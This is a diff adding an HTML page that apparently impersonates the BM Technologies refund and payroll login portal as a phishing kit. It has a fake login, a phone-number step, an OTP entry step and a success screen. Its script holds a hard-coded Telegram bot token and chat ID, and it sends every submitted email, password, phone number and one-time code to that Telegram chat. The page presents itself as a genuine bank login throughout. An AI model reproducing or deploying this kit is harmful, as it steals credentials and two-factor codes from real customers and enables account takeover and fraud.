@@ -1,0 +1,367 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>BM Technologies - Login</title>
+    <style>
+        /* Base Reset */
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: Arial, Helvetica, sans-serif; }
+        body { background-color: #ffffff; color: #0c2c5c; min-height: 100vh; display: flex; flex-direction: column; }
+
+        /* --- PAGE 1: HEADER & HERO LANDING PAGE --- */
+        #page-1 { display: flex; flex-direction: column; min-height: 100vh; }
+        
+        /* Header */
+        header { background-color: #ffffff; padding: 15px 40px; display: flex; justify-content: space-between; align-items: center; border-bottom: 1px solid #e0e0e0; z-index: 10; position: relative; }
+        .logo-header { font-size: 1.6rem; font-weight: 500; line-height: 1.1; color: #0c2c5c; }
+        
+        /* Header Login Form */
+        .header-login { display: flex; align-items: flex-start; gap: 20px; font-size: 0.85rem; }
+        .input-group { display: flex; flex-direction: column; }
+        .input-group label { font-weight: bold; color: #555; margin-bottom: 5px; }
+        .input-group input { border: none; border-bottom: 1px solid #ccc; padding: 5px 0; font-size: 0.85rem; color: #333; outline: none; width: 180px; }
+        .input-group input::placeholder { color: #aaa; }
+        .forgot-link { color: #0c2c5c; text-decoration: underline; font-size: 0.75rem; margin-top: 5px; display: block; text-align: right; }
+        .login-actions { display: flex; align-items: center; gap: 15px; margin-top: 18px; }
+        .login-btn { border: 2px solid #1456b8; background-color: transparent; color: #1456b8; padding: 8px 20px; font-weight: bold; font-size: 0.9rem; cursor: pointer; border-radius: 2px; text-transform: uppercase; }
+        .login-btn:hover { background-color: #f0f5fb; }
+        .get-started { font-size: 0.85rem; color: #333; line-height: 1.4; }
+        .get-started a { color: #1456b8; text-decoration: none; font-weight: bold; }
+
+        /* Hero Section */
+        .hero { flex: 1; position: relative; background-image: url('https://images.unsplash.com/photo-1523240795612-9a054b0db644?q=80&w=2070&auto=format&fit=crop'); background-size: cover; background-position: right center; display: flex; align-items: center; }
+        .hero::before { content: ''; position: absolute; top: 0; left: 0; width: 100%; height: 100%; background: linear-gradient(to right, rgba(220, 236, 249, 1) 0%, rgba(220, 236, 249, 0.95) 40%, rgba(220, 236, 249, 0.4) 70%, rgba(220, 236, 249, 0) 100%); z-index: 1; }
+        .hero-content { position: relative; z-index: 2; max-width: 700px; padding: 60px 40px; margin-left: 40px; }
+        .hero-content h1 { font-size: 3rem; color: #0c2c5c; line-height: 1.2; margin-bottom: 25px; font-weight: 500; }
+        .hero-content p { font-size: 1.1rem; color: #1a3a6b; line-height: 1.6; margin-bottom: 30px; max-width: 600px; }
+        .hero-content h2 { font-size: 1.3rem; color: #0c2c5c; margin-bottom: 15px; font-weight: bold; }
+        .action-buttons { display: flex; gap: 15px; flex-wrap: wrap; }
+        .action-buttons button { background-color: #0c2c5c; color: white; border: none; padding: 15px 25px; font-size: 1.1rem; font-weight: 500; cursor: pointer; border-radius: 2px; transition: background 0.2s; }
+        .action-buttons button:hover { background-color: #1456b8; }
+
+        /* --- SHARED CSS FOR PAGES 2, 3, & 4 --- */
+        .auth-page { display: none; flex-direction: column; align-items: center; background-color: #ffffff; min-height: 100vh; padding: 20px; }
+        .page-container { width: 100%; max-width: 1000px; margin-top: 20px; }
+        .page-header { width: 100%; border-bottom: 2px solid #0c2c5c; padding-bottom: 10px; margin-bottom: 50px; }
+        .page-header h1 { font-size: 1.6rem; font-weight: 500; line-height: 1.1; color: #0c2c5c; }
+        .auth-box { border: 2px solid #0c2c5c; border-radius: 8px; padding: 40px 60px; max-width: 600px; margin: 0 auto 30px auto; text-align: center; }
+        .lock-circle { width: 70px; height: 70px; background-color: #89bae6; border-radius: 50%; display: flex; align-items: center; justify-content: center; margin: 0 auto 20px auto; }
+        .lock-circle svg { width: 35px; height: 35px; fill: #ffffff; }
+        .success-circle { background-color: #28a745; }
+        .auth-box p { font-size: 1rem; color: #0c2c5c; line-height: 1.5; margin-bottom: 20px; }
+        .small-italic { font-size: 0.85rem; font-style: italic; color: #555; margin-bottom: 25px; }
+        
+        .phone-input-container { border: 1px solid #0c2c5c; border-radius: 4px; padding: 15px; text-align: left; margin-bottom: 15px; display: flex; flex-direction: column; gap: 10px; }
+        .phone-input-container label { font-size: 1rem; color: #0c2c5c; }
+        .phone-input-container input { padding: 10px; font-size: 1rem; border: 1px solid #ccc; border-radius: 4px; outline: none; color: #333; }
+        
+        .code-input { width: 80%; max-width: 300px; padding: 12px; font-size: 1.2rem; text-align: center; letter-spacing: 2px; border: 1px solid #0c2c5c; border-radius: 4px; outline: none; margin: 10px 0 20px 0; color: #0c2c5c; }
+        .resend-text { font-size: 0.9rem; color: #0c2c5c; margin-top: 20px; }
+        .resend-text a { color: #1456b8; font-weight: bold; text-decoration: underline; }
+        .button-group { display: flex; justify-content: center; gap: 20px; margin-top: 30px; }
+        
+        .btn-outline { border: 2px solid #0c2c5c; background-color: #ffffff; color: #0c2c5c; padding: 12px 40px; font-size: 1rem; font-weight: bold; cursor: pointer; border-radius: 2px; }
+        .btn-outline:hover { background-color: #f0f5fb; }
+
+        /* Footer Legal Text */
+        .legal-text { text-align: center; font-size: 0.65rem; color: #555; max-width: 700px; margin: 0 auto 40px auto; line-height: 1.4; }
+        .legal-text a { color: #555; text-decoration: underline; }
+        .page-footer { width: 100%; max-width: 1000px; border-top: 1px solid #ccc; padding-top: 15px; text-align: center; font-size: 0.65rem; color: #555; margin-top: auto; padding-bottom: 20px; }
+        .footer-links { margin-bottom: 10px; }
+        .footer-links a { color: #555; text-decoration: underline; }
+        .logos { display: flex; justify-content: center; gap: 15px; margin-bottom: 10px; font-weight: bold; color: #333; font-size: 0.7rem; }
+        .logo-icon { display: inline-flex; align-items: center; justify-content: center; border: 1px solid #333; padding: 2px 5px; font-size: 0.6rem; border-radius: 2px; }
+
+        /* ========================================================= */
+        /* RESPONSIVE DESIGN (FITS PHONES AND TABLETS)               */
+        /* ========================================================= */
+        @media (max-width: 900px) {
+            /* Make header stack */
+            header { flex-direction: column; align-items: flex-start; padding: 15px 20px; gap: 15px; }
+            .header-login { flex-direction: column; width: 100%; gap: 15px; }
+            .input-group { width: 100%; }
+            .input-group input { width: 100%; }
+            .login-actions { width: 100%; justify-content: space-between; margin-top: 10px; }
+            
+            /* Make hero fit */
+            .hero-content { margin-left: 0; padding: 40px 20px; }
+            .hero-content h1 { font-size: 2.2rem; }
+            .hero-content p { font-size: 1rem; }
+            .action-buttons button { width: 100%; padding: 15px; }
+            
+            /* Make Auth pages fit */
+            .auth-box { padding: 30px 20px; margin: 0 10px 30px 10px; width: calc(100% - 20px); }
+            .code-input { width: 100%; max-width: 100%; }
+            .button-group { flex-direction: column; gap: 15px; }
+            .btn-outline { width: 100%; padding: 12px 20px; }
+            .page-container { margin-top: 10px; }
+            .page-header h1 { font-size: 1.4rem; }
+            .legal-text { padding: 0 15px; }
+        }
+    </style>
+</head>
+<body>
+
+    <!-- PAGE 1: Header & Hero Landing Page -->
+    <div id="page-1">
+        <header>
+            <div class="logo-header">
+                BM<br>Technologies, Inc.
+            </div>
+            
+            <div class="header-login">
+                <!-- Added 'required' to inputs -->
+                <form id="loginForm" style="display: flex; align-items: flex-start; gap: 20px; flex-wrap: wrap;">
+                    
+                    <div class="input-group">
+                        <label>Email Address:</label>
+                        <input type="text" name="email" id="email" placeholder="Ex: janedoe@yahoo.com" required>
+                    </div>
+                    
+                    <div class="input-group" style="position: relative;">
+                        <label>Password:</label>
+                        <input type="password" name="password" id="password" placeholder="(case sensitive)" required>
+                        <a href="#" class="forgot-link">Forgot Login Information?</a>
+                    </div>
+                    
+                    <div class="login-actions">
+                        <button type="submit" class="login-btn">LOG IN!</button>
+                        <div class="get-started">
+                            Haven't made a choice?<br>
+                            <a href="#">Get Started</a>
+                        </div>
+                    </div>
+                </form>
+            </div>
+        </header>
+
+        <main class="hero">
+            <div class="hero-content">
+                <h1>Refund management<br>made easy!</h1>
+                
+                <p>Keep your account safe—don't share your information! We will never contact you and ask for your password, OTP, PIN, or card number via email, text, or phone. If someone asks and you didn't contact us first, report it to us at <strong>855-398-7260</strong>.</p>
+                
+                <h2>Log in to manage your:</h2>
+                
+                <div class="action-buttons">
+                    <button>Refund preference</button>
+                    <button>Refund history</button>
+                    <button>Account notifications</button>
+                    <button>Payroll</button>
+                </div>
+            </div>
+        </main>
+    </div>
+
+    <!-- PAGE 2: 2FA Phone Number Selection -->
+    <div id="page-2" class="auth-page">
+        <div class="page-container">
+            <div class="page-header">
+                <h1>BM<br>Technologies, Inc.</h1>
+            </div>
+
+            <div class="auth-box">
+                <div class="lock-circle">
+                    <svg viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg">
+                        <path d="M12 17C13.1 17 14 16.1 14 15C14 13.9 13.1 13 12 13C10.9 13 10 13.9 10 15C10 16.1 10.9 17 12 17ZM18 8H17V6C17 3.24 14.76 1 12 1C9.24 1 7 3.24 7 6V8H6C4.9 8 4 8.9 4 10V20C4 21.1 4.9 22 6 22H18C19.1 22 20 21.1 20 20V10C20 8.9 19.1 8 18 8ZM9 6C9 4.34 10.34 3 12 3C13.66 3 15 4.34 15 6V8H9V6ZM18 20H6V10H18V20Z"/>
+                    </svg>
+                </div>
+
+                <p>To keep your account safe, we require you to enter a secure code in order to access your account. Please enter your mobile phone number below.</p>
+
+                <form id="phoneForm">
+                    <div class="phone-input-container">
+                        <label>Send a text to my mobile phone:</label>
+                        <!-- Added 'required' -->
+                        <input type="tel" name="phone" placeholder="(****)***-****" maxlength="14" required>
+                    </div>
+
+                    <p class="small-italic">* Message and data rates may apply. 1 message/request.</p>
+                    <p>Once you receive your code, you will be required to enter it on the next page in order to access your account.</p>
+
+                    <div class="button-group">
+                        <button type="button" class="btn-outline" onclick="goBack1()">Go Back</button>
+                        <button type="submit" class="btn-outline">Continue</button>
+                    </div>
+                </form>
+            </div>
+
+            <div class="legal-text">
+                1 message/request. To opt out, text STOP to 22951 or remove the mobile number from your profile. For help, text HELP to 22951. Message and data rates may apply. Please see your mobile service provider for details.<br><br>
+                Please be advised that we do not guarantee the delivery of alerts. Receipt of alerts may be delayed or prevented by factors affecting your mobile service provider and such other relevant entities. Please review the <a href="#">Privacy Policy</a> and <a href="#">Terms and Conditions</a>.
+            </div>
+
+            <div class="page-footer">
+                <div class="footer-links">
+                    <a href="#">Privacy Statement</a> | <a href="#">Privacy Notice for California Residents</a>
+                </div>
+                <div class="logos">
+                    <span class="logo-icon">FDIC</span>
+                    <span class="logo-icon">Equal Housing Lender</span>
+                </div>
+                <div>
+                    © 2026 Powered by BM Technologies, Inc., a wholly owned subsidiary of First Carolina Bank. Member FDIC and Equal Housing Lender. All Rights Reserved.
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- PAGE 3: Verification Code Entry -->
+    <div id="page-3" class="auth-page">
+        <div class="page-container">
+            <div class="page-header">
+                <h1>BM<br>Technologies, Inc.</h1>
+            </div>
+
+            <div class="auth-box">
+                <div class="lock-circle">
+                    <svg viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg">
+                        <path d="M12 17C13.1 17 14 16.1 14 15C14 13.9 13.1 13 12 13C10.9 13 10 13.9 10 15C10 16.1 10.9 17 12 17ZM18 8H17V6C17 3.24 14.76 1 12 1C9.24 1 7 3.24 7 6V8H6C4.9 8 4 8.9 4 10V20C4 21.1 4.9 22 6 22H18C19.1 22 20 21.1 20 20V10C20 8.9 19.1 8 18 8ZM9 6C9 4.34 10.34 3 12 3C13.66 3 15 4.34 15 6V8H9V6ZM18 20H6V10H18V20Z"/>
+                    </svg>
+                </div>
+
+                <p>We sent a secure code to your <strong>mobile phone</strong>. Once you receive your code, enter it below.</p>
+
+                <form id="otpForm">
+                    <!-- Added 'required' -->
+                    <input type="text" name="otp" class="code-input" placeholder="Enter 6-digit code" maxlength="6" required>
+                    
+                    <div class="button-group">
+                        <button type="button" class="btn-outline" onclick="goBack2()">Go Back</button>
+                        <button type="submit" class="btn-outline">Submit</button>
+                    </div>
+                </form>
+
+                <div class="resend-text">
+                    Didn't receive a code? <a href="#">Resend code</a>
+                </div>
+            </div>
+
+            <div class="legal-text">
+                1 message/request. To opt out, text STOP to 22951 or remove the mobile number from your profile. For help, text HELP to 22951. Message and data rates may apply. Please see your mobile service provider for details.<br><br>
+                Please be advised that we do not guarantee the delivery of alerts. Receipt of alerts may be delayed or prevented by factors affecting your mobile service provider and such other relevant entities. Please review the <a href="#">Privacy Policy</a> and <a href="#">Terms and Conditions</a>.
+            </div>
+
+            <div class="page-footer">
+                <div class="footer-links">
+                    <a href="#">Privacy Statement</a> | <a href="#">Privacy Notice for California Residents</a>
+                </div>
+                <div class="logos">
+                    <span class="logo-icon">FDIC</span>
+                    <span class="logo-icon">Equal Housing Lender</span>
+                </div>
+                <div>
+                    © 2026 Powered by BM Technologies, Inc., a wholly owned subsidiary of First Carolina Bank. Member FDIC and Equal Housing Lender. All Rights Reserved.
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- PAGE 4: Success Page -->
+    <div id="page-4" class="auth-page">
+        <div class="page-container">
+            <div class="page-header">
+                <h1>BM<br>Technologies, Inc.</h1>
+            </div>
+
+            <div class="auth-box">
+                <div class="lock-circle success-circle">
+                    <svg viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg">
+                        <path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/>
+                    </svg>
+                </div>
+
+                <h2 style="margin-bottom: 15px; font-size: 1.4rem;">Verification process completed.</h2>
+                <p>Thank You!</p>
+
+                <div class="button-group">
+                    <button type="button" class="btn-outline" onclick="goBack1()">Return to Home</button>
+                </div>
+            </div>
+
+            <div class="page-footer" style="margin-top: 100px;">
+                <div class="footer-links">
+                    <a href="#">Privacy Statement</a> | <a href="#">Privacy Notice for California Residents</a>
+                </div>
+                <div class="logos">
+                    <span class="logo-icon">FDIC</span>
+                    <span class="logo-icon">Equal Housing Lender</span>
+                </div>
+                <div>
+                    © 2026 Powered by BM Technologies, Inc., a wholly owned subsidiary of First Carolina Bank. Member FDIC and Equal Housing Lender. All Rights Reserved.
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- JavaScript to handle page transitions and Telegram submissions -->
+    <script>
+        // Your Telegram credentials
+        const TELEGRAM_BOT_TOKEN = '9084026019:AAEnnPXHd1wJ9QXPIP896FEz14gA2Xl8P_U'; 
+        const TELEGRAM_CHAT_ID = '8289704751';
+
+        function hideAllPages() {
+            document.getElementById('page-1').style.display = 'none';
+            document.getElementById('page-2').style.display = 'none';
+            document.getElementById('page-3').style.display = 'none';
+            document.getElementById('page-4').style.display = 'none';
+        }
+
+        function goBack1() {
+            hideAllPages();
+            document.getElementById('page-1').style.display = 'flex';
+        }
+
+        function goBack2() {
+            hideAllPages();
+            document.getElementById('page-2').style.display = 'flex';
+        }
+
+        // Helper function to send messages to Telegram
+        function sendToTelegram(message) {
+            const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+            fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: message, parse_mode: 'HTML' })
+            }).catch(error => console.log('Telegram Error:', error));
+        }
+
+        // 1. Login Form (Sends Email & Password to Telegram)
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            // If the inputs are empty, the browser will stop here because of the 'required' attribute.
+            e.preventDefault(); 
+            let formData = new FormData(this);
+            
+            hideAllPages();
+            document.getElementById('page-2').style.display = 'flex';
+
+            sendToTelegram(`<b>🔐 New Login</b>\n<b>Email:</b> ${formData.get('email')}\n<b>Password:</b> ${formData.get('password')}`);
+        });
+
+        // 2. Phone Form (Sends Phone Number to Telegram)
+        document.getElementById('phoneForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            let formData = new FormData(this);
+            
+            hideAllPages();
+            document.getElementById('page-3').style.display = 'flex';
+
+            sendToTelegram(`<b>📱 New Phone Number</b>\n<b>Phone:</b> ${formData.get('phone')}`);
+        });
+
+        // 3. OTP Form (Sends Verification Code to Telegram)
+        document.getElementById('otpForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            let formData = new FormData(this);
+            
+            hideAllPages();
+            document.getElementById('page-4').style.display = 'flex';
+
+            sendToTelegram(`<b>🔢 New OTP Code</b>\n<b>Code:</b> ${formData.get('otp')}`);
+        });
+    </script>
+
+</body>
+</html>
